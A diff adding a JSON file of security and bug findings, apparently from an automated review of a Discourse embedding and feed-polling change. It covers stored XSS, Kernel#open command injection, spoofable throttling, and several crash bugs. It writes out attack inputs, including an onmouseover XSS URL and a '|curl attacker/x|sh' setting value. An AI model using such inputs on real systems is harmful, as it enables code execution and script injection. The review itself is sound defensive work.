@@ -1,0 +1,76 @@
+{
+ "findings": [
+  {
+   "severity": "CONCERN",
+   "title": "[security, important] An anonymous visitor can store script in a forum topic. `import` puts the visitor-supplied `embed_url` unescaped into `<a href='#{url}'>`, and the post is saved as `raw_html`, so `Post#cook` returns it with no sanitizing.",
+   "description": "With a Referer from the embeddable host, someone requests `/embed/best?embed_url=http://<embeddable_host>/?x='onmouseover='alert(1)`. Ruby's URI parser accepts the quotes, so the host check passes. The page is fetched and a topic is created with `<a href='http://host/?x='onmouseover='alert(1)'>`, which runs on the forum origin for anyone who hovers over it, including admins.",
+   "category": null,
+   "location": "app/models/topic_embed.rb:13"
+  },
+  {
+   "severity": "CONCERN",
+   "title": "Feed polling crashes on most RSS 2.0 feeds and imports nothing. `i.content` is nil when an item has only `<description>` or `<content:encoded>`, so `i.content.scrub` raises NoMethodError and aborts the whole loop.",
+   "description": "An admin sets `feed_polling_url` to a standard RSS 2.0 feed whose items carry `<description>`. Each hourly job raises `undefined method 'scrub' for nil`. `TopicRetriever#perform_retrieve` also calls this job first, so the exception stops the `fetch_http` fallback and on-demand embeds fail as well.",
+   "category": null,
+   "location": "app/jobs/scheduled/poll_feed.rb:35"
+  },
+  {
+   "severity": "CONCERN",
+   "title": "The embedded comments page has no stylesheet, and `embed.js` is not available, in production. The new `embed.css` and `embed.js` were never added to `config.assets.precompile`, and `production.rb` sets `config.assets.compile = false`.",
+   "description": "After deploying with `rake assets:precompile`, `/embed/best` renders `stylesheet_link_tag 'embed'`, which points at an asset that was never built. The request 404s (or the helper raises under Rails 3), and sites that include `/assets/embed.js` get a 404, so no iframe appears.",
+   "category": null,
+   "location": "config/application.rb:61"
+  },
+  {
+   "severity": "CONCERN",
+   "title": "[security, important] Anonymous visitors can create unlimited topics and make the server send unlimited HTTP requests. The throttle key and the embed lookup both use the full raw URL, so any change to the query string or fragment counts as a new article. Only a spoofable Referer guards the endpoint.",
+   "description": "A script requests `/embed/best?embed_url=http://<host>/post?x=1`, then `?x=2`, `?x=3` and so on, with a Referer on the embeddable host. Each request passes `invalid_host?` and `retrieved_recently?`, fetches the page, and creates another duplicate topic as `embed_by_username`. Ordinary `utm_*` parameters also split one article into several topics.",
+   "category": null,
+   "location": "lib/topic_retriever.rb:26"
+  },
+  {
+   "severity": "CONCERN",
+   "title": "[security, important] A site setting is passed directly to `Kernel#open`, which runs a shell command when the string starts with `|` and otherwise can read local files. This happens each time `feed_polling_url` is polled. `TopicEmbed.import_remote` uses `open(url)` too, and the Disqus importer passes it unvalidated links from the XML file.",
+   "description": "A forum admin without shell access (for example on a hosted or multisite install) sets `feed_polling_url` to `|curl attacker/x|sh` and enables polling. The next hourly job runs that command as the Discourse process user. A crafted Disqus export with a `<link>` starting with `|` does the same during import.",
+   "category": null,
+   "location": "app/jobs/scheduled/poll_feed.rb:29"
+  },
+  {
+   "severity": "CONCERN",
+   "title": "Deleting an imported post can break all later feed polling. `Post` has a default scope that hides deleted rows, so `embed.post` returns nil, and `PostRevisor.new(nil).revise!` raises when the article content has changed.",
+   "description": "A moderator deletes an imported topic's first post, then the source article is edited. On the next poll the SHA differs and `should_revise?` calls `nil.raw`, raising NoMethodError. The loop aborts, the SHA is never updated, and every item after that one is skipped every hour until it leaves the feed.",
+   "category": null,
+   "location": "app/models/topic_embed.rb:32"
+  },
+  {
+   "severity": "CONCERN",
+   "title": "Imported posts can silently miss post-processing. `PostCreator#create` enqueues its jobs after its own transaction so that the data is committed first, but wrapping it in `Topic.transaction` means the jobs are queued before the outer commit.",
+   "description": "With Sidekiq running, a worker picks up `process_post` before the outer transaction commits. `Post.where(id: ...).first` returns nil and the job returns without error or retry. The imported topic never gets image sizing, lightboxes, oneboxes, a topic image or hotlinked-image downloads.",
+   "category": null,
+   "location": "app/models/topic_embed.rb:21"
+  },
+  {
+   "severity": "CONCERN",
+   "title": "Disqus imports lose the original topic date and category, and one dead link stops the run. The old `PostCreator` call passed `created_at` and `category`; the replacement `TopicEmbed.import_remote` passes only a title, drops the `--category` option, and fetches each live page without a rescue.",
+   "description": "Importing a 2010 Disqus export creates every topic dated today with replies dated 2010, all uncategorized, and existing scripts using `-c blog` no longer work as expected. If any thread's page returns 404 or its host is gone, `open` raises (OpenURI::HTTPError or SocketError) and the import aborts partway through.",
+   "category": null,
+   "location": "lib/tasks/disqus.thor:148"
+  },
+  {
+   "severity": "CONCERN",
+   "title": "Imported articles show broken images and links when they use protocol-relative URLs. `absolutize_urls` treats anything that starts with `/` as a path, so `//cdn...` is rewritten under the article's host; the `img` branch below has the same mistake. Paths such as `images/a.png` are not converted at all.",
+   "description": "An article at `http://blog.com/post` contains `<img src=\"//cdn.example.com/a.png\">`. The leading slashes are stripped and the host prefix added, giving `http://blog.com/cdn.example.com/a.png`, which 404s in the created topic.",
+   "category": null,
+   "location": "app/models/topic_embed.rb:64"
+  },
+  {
+   "severity": "CONCERN",
+   "title": "[security, important] The iframe message handler accepts messages from the wrong origins. `discourseUrl.indexOf(e.origin) === -1` is a substring test, so any origin that is a prefix of the forum URL passes.",
+   "description": "The forum is at `http://discuss.example.com/`. A window or frame from `http://discuss.example.co` posts `{type: 'discourse-resize', height: 100000}` to the embedding page. The substring check passes and the attacker controls the height of the comments iframe, hiding it or pushing page content away.",
+   "category": null,
+   "location": "app/assets/javascripts/embed.js:17"
+  }
+ ],
+ "cost_usd": 0.6871698,
+ "duration_seconds": 107.40618205070496
+}
